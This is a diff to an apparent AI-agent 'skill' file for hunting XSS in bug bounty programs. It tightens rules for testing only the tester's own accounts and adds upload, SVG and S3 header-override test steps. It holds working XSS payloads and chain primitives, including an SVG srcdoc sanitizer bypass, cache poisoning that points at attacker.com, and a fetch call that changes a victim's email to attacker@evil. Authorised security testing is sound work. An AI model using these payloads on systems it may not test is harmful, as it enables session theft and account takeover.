@@ -1,11 +1,11 @@
 ---
 name: hunt-xss
-description: Hunting skill for xss vulnerabilities. Built from 174 public bug bounty reports. Use when hunting xss on any target. For markup injection that reflects raw HTML but does NOT execute JavaScript (no `<script>`/event-handler execution), see hunt-html-injection — escalate here once script execution is possible.
+description: Hunting skill for xss vulnerabilities. Built from 174 public bug bounty reports. Use when hunting xss on any target. Markup injection that reflects raw HTML but does not execute JavaScript is not XSS yet; escalate once script execution is possible.
 sources: github, hackerone_public
 report_count: 174
 ---
 
-> Adapted from `hunt-xss` in Claude-BugHunter (Sachin Sharma / elementalsouls, https://github.com/elementalsouls/Claude-BugHunter), licensed CC BY 4.0. Changes: commands and procedures rewritten to this repository's operating rules (no scanners, no brute force, no out-of-band callback services, own accounts only); program-specific references removed; header added. See NOTICE.
+> Adapted from `hunt-xss` in Claude-BugHunter (Sachin Sharma / elementalsouls, https://github.com/elementalsouls/Claude-BugHunter), licensed CC BY 4.0. Changes: commands and procedures rewritten to this repository's operating rules (no scanners, no brute force, no third-party callback services, own accounts only); program-specific references removed; header added. See NOTICE.
 
 ## Autonomous Testing Priority
 
@@ -62,7 +62,7 @@ XSS is high-value when it combines **privileged context + persistent delivery + 
 
 ## Execution-Or-It-Didn't-Happen Gate (Blind / Stored XSS)
 
-For blind and stored XSS, claims require proof of execution, the same as blind SSRF. **Our rules forbid OOB callback services** (Collaborator, oastify, XSS Hunter, interactsh). Execution is proven in a viewer we control: our own second account or own admin/agent role opens the object in our own browser (playwright), or the payload renders in a mail to our own inbox, or the payload writes a visible marker in-app (a comment, a renamed own object) that only executed script could create.
+For blind and stored XSS, claims require proof of execution, the same as blind SSRF. **Our rules forbid third-party OOB services** (Collaborator, oastify, XSS Hunter, interactsh). For a viewer we cannot open, our own receiver (`tools/oob`, docs/oob.md), may record the callback, and only when the engagement's `oob` capability is valid. Otherwise execution is proven in a viewer we control: our own second account or own admin/agent role opens the object in our own browser (playwright), or the payload renders in a mail to our own inbox, or the payload writes a visible marker in-app (a comment, a renamed own object) that only executed script could create.
 
 ### What is NOT confirmation
 
@@ -160,7 +160,11 @@ $(location
 
 5. **Hunt SVG and file upload vectors** — Upload SVG files containing `<script>` tags. Check Content-Type response header. Test if CSP applies to SVG responses separately. Full upload marker set (served origin, type, path, service worker): hunt-chains #33.
 
-5b. **Markup without script (no execution yet):** try DOM clobbering of globals the app reads (`<a id=config><a id=config name=url href=//x>` style: two same-id elements make `window.config.url` an attacker string), and CSS injection only when the leak lands in an in-app channel we can read (otherwise park it as gadget `css-injection` in `notes/primitives.md`). CRLF into headers: hunt-advanced T8.
+5a. **Upload rendering** (precondition: upload or import with a client-side preview, or SVG served from the app origin). Upload to our own account, one each: a file named `<img src=x onerror=console.log(1)>.zip`, and an SVG holding `<iframe xmlns="http://www.w3.org/1999/xhtml" srcdoc="<script>console.log('BBX-ns')</script>">`, which some SVG sanitizers let through. Proof: the console line fires in B's browser on the app origin; without script, an injected `formaction` button that submits a state change. Control: text rendering shows the name literally; an SVG sent as attachment or sandboxed does not run. Stop at the marker and delete the files. Rule fit OK. Not lab-tested. Source: https://portswigger.net/research/scalable-vector-grief
+
+5b. **Response-header override on downloads** (precondition: a download URL on an app origin backed by S3-compatible storage, our own file). Request it once with `&response-content-type=text/html&response-content-disposition=inline`. Proof: the content type changes and our marker script runs when B opens the file A shared. Control: the URL without the parameters downloads as attachment. Do not request a cached or public variant unless the policy covers cache poisoning. Rule fit OK. Not lab-tested. Source: https://portswigger.net/research/pwned-as-intended
+
+5c. **Markup without script (no execution yet):** try DOM clobbering of globals the app reads (`<a id=config><a id=config name=url href=//x>` style: two same-id elements make `window.config.url` an attacker string), and CSS injection only when the leak lands in an in-app channel we can read (otherwise park it as gadget `css-injection` in `notes/primitives.md`). CRLF into headers: hunt-advanced T8.
 
 6. **Test markdown/documentation renderers** — In wiki, README, or doc fields, try: `[text](javascript:alert(1))`, inline HTML injection, Kroki/Mermaid payloads, RDoc `link:javascript:` syntax.
 
@@ -390,15 +394,14 @@ XSS as a standalone finding gets paid at Low-Medium on mature programs. Real pay
 - **B.** Identify an unkeyed input that influences the cached body — typically `X-Forwarded-Host`, `X-Original-URL`, an unkeyed cookie, or a parameter stripped from the cache key but reflected in the body.
 - **C.** Send a single request with the XSS payload via the unkeyed input. Cache stores the poisoned response. Every subsequent CDN-edge visitor receives it for the full TTL.
 - **Impact:** Self-inflicted reflected XSS becomes persistent stored XSS affecting every visitor in the affected geo until cache expires. No per-victim interaction required.
-- **Real shape:** Glassdoor reflected→stored XSS via cache poisoning, H1 #1424094 (2021-2022); Kettle "Practical Web Cache Poisoning" research. Cross-refs `hunt-cache-poison` Disclosed Report Citation #4.
-
+- **Real shape:** Glassdoor reflected→stored XSS via cache poisoning, H1 #1424094 (2021-2022); Kettle "Practical Web Cache Poisoning" research.
 ### Chain 2 — Self-XSS + CSRF Trigger → Effective Stored XSS → ATO
 
 - **A.** Confirm self-XSS in a profile field (`bio`, `display_name`, `signature`) — payload only executes when the same logged-in user views their own profile.
 - **B.** Find a CSRF-vulnerable endpoint that mutates that field (no anti-CSRF token, or `text/plain` enctype bypass).
 - **C.** Craft attacker-hosted page that submits the CSRF form setting `bio` to the XSS payload. Victim visits attacker page → CSRF fires → victim's profile updated → victim's next visit to their own profile executes attacker JS.
 - **Impact:** Self-XSS that "doesn't pay" becomes ATO. The payload runs in the victim's authenticated session — extract cookie, force email change via XHR, password reset → full ATO.
-- **Real shape:** Multiple H1 disclosures 2019-2023 across social platforms. Cross-refs `hunt-csrf` step 7 (form-based CSRF on profile mutation).
+- **Real shape:** Multiple H1 disclosures 2019-2023 across social platforms. Cross-refs hunt-ato (CSRF on takeover-relevant actions).
 
 ### Chain 3 — DOM XSS on /signin or /oauth Callback → Fragment Token Capture → ATO
 
@@ -414,7 +417,7 @@ XSS as a standalone finding gets paid at Low-Medium on mature programs. Real pay
 - **B.** CSP frequently applies to HTML responses but NOT to `image/svg+xml` responses. The SVG executes JS in the context of whichever origin serves it.
 - **C.** If the SVG is served same-origin (common when uploads go to `target.com/uploads/<sha>.svg`), the executing JS has full session-cookie access and can call any same-origin API.
 - **Impact:** Stored XSS on the trusted origin without going through any reflected/stored content vector — bypasses CSP entirely; pulls session cookies, calls password-change endpoints, ATO.
-- **Real shape:** Multiple disclosed cases across SaaS uploaders; cross-refs `hunt-file-upload` SVG section and `hunt-xxe` Disclosed Report Citation #3 and #4 (Zivver/Lab45 SVG-upload chains).
+- **Real shape:** Multiple disclosed cases across SaaS uploaders; compare the Zivver/Lab45 SVG-upload chains.
 
 ### Chain 5 — postMessage XSS + Origin Check Bypass → Cross-Origin Token Exfil → ATO
 
@@ -437,18 +440,16 @@ XSS as a standalone finding gets paid at Low-Medium on mature programs. Real pay
 When you confirm XSS at A, immediately ask: what state-changing endpoint or token store does this JS now have access to? *Where does the payload run, and who sees it?* The chain payout is 5-20x the standalone XSS payout. Discipline gate before submission: do not file XSS as "Critical" without demonstrating the terminal impact (ATO / token exfil / privilege escalation); file as Medium otherwise.
 
 Cross-references:
-- `hunt-cache-poison` — Chain 1
-- `hunt-csrf` — Chain 2
+- `hunt-advanced` T12 — Chain 1
+- `hunt-ato` — Chain 2
 - `hunt-oauth` — Chains 3, 5
-- `hunt-file-upload` / `hunt-xxe` — Chain 4
+- `hunt-chains` #33, `hunt-injection` (XXE) — Chain 4
 - `hunt-ato` — terminal impact for Chains 2, 3, 4, 5
 
 ---
 
 ## Related Skills & Chains
 
-- **`hunt-cache-poison`** — Reflected XSS becomes stored-equivalent at CDN scale when the vulnerable parameter is unkeyed. Chain primitive: `X-Forwarded-Host: attacker.com` poisons a cached response whose `<script src=...>` now points at attacker.com → every CDN-edge visitor executes attacker JS without any per-victim interaction.
-- **`hunt-csrf`** — XSS on origin auto-defeats SameSite=Lax and same-origin checks for state-changing endpoints. Chain primitive: stored XSS in profile bio → fetch(`/settings/email`, {method:'POST', body:'email=attacker@evil'}) executes with victim's cookies and origin → silent email takeover → password reset → full ATO without the victim ever leaving the page.
-- **`hunt-http-smuggling`** — Smuggling delivers an XSS payload into the response queue of the NEXT victim's request, even on endpoints that sanitize their own inputs. Chain primitive: smuggle a request whose response (carrying attacker HTML) is served as the body of the next legitimate user's GET / → reflected XSS at every visitor without any URL parameter visible in their address bar.
-- **`security-arsenal`** — Reach for the XSS payload bank (SVG+style, math+style mXSS, CSP-bypass JSONP gadgets, HTML5 event handlers WAFs miss) before hand-crafting payloads; also the always-rejected list to confirm self-XSS / alert-only PoCs are not submittable.
+- **`hunt-advanced` T12** — Reflected XSS becomes stored-equivalent at CDN scale when the vulnerable parameter is unkeyed. Chain primitive: `X-Forwarded-Host: attacker.com` poisons a cached response whose `<script src=...>` now points at attacker.com → every CDN-edge visitor executes attacker JS without any per-victim interaction.
+- **`hunt-ato`** — XSS on origin auto-defeats SameSite=Lax and same-origin checks for state-changing endpoints. Chain primitive: stored XSS in profile bio → fetch(`/settings/email`, {method:'POST', body:'email=attacker@evil'}) executes with victim's cookies and origin → silent email takeover → password reset → full ATO without the victim ever leaving the page.
 - **`triage-validation`** — Run the Pre-Severity Gate before claiming Critical on stored XSS that only fires in the attacker's own session, or before claiming reflected XSS where the canary appears HTML-encoded (`&lt;`) in the response body — those are the two most common downgrade-to-N/A traps.
